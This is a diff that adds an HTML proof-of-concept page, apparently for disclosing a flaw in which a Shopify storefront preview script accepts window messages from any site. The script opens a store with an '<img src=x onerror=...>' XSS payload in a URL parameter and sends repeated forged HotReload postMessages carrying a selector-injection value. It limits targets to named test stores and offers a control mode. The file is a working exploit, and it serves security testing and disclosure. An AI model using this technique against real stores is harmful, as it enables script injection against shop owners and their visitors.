@@ -1,0 +1,29 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>zq-3332 test page</title>
+<h3>Security test page (own dev store only)</h3>
+<p>Demonstrates: the storefront preview script accepts a window message from any site. Store and theme come from the address fragment: #STORE,THEMEID,mode (mode = attack or control)</p>
+<button id="go" style="font-size:20px;padding:12px">Open store preview</button>
+<pre id="log"></pre>
+<script>
+const [store, theme, mode, skip] = location.hash.slice(1).split(',');
+const log = s => document.getElementById('log').textContent += s + '\n';
+if (!/^xenoids-sh4-[abc]$/.test(store)) { log('own test stores only'); throw 1; }
+const base = 'https://' + store + '.myshopify.com/';
+const P = mode === 'control' ? '<i>zqcontrol</i>' : '<img src=x onerror=alert(document.domain)>';
+addEventListener('message', e => { if (e.origin === base.slice(0, -1)) log('from ' + e.origin + ': ' + String(JSON.stringify(e.data)).slice(0, 600)); });
+document.getElementById('go').onclick = () => {
+  const target = base + '?sections=' + encodeURIComponent(P) + '&x;sections';
+  const w = window.open(skip ? target : base + '?preview_theme_id=' + theme, 'zqstore');
+  if (!skip) setTimeout(() => { w.location = target; }, 5000);
+  log('opened');
+  let n = 0;
+  const t = setInterval(() => {
+    w.postMessage({ type: 'StorefrontMessage::HotReload', payload: {
+      version: '1', themeId: theme, type: 'update', sync: 'remote', key: 'sections/zq.liquid',
+      payload: { sectionNames: ["'],[id^='shopify-section"] } } }, base);
+    if (++n > 12) clearInterval(t);
+  }, 2000);
+};
+</script>
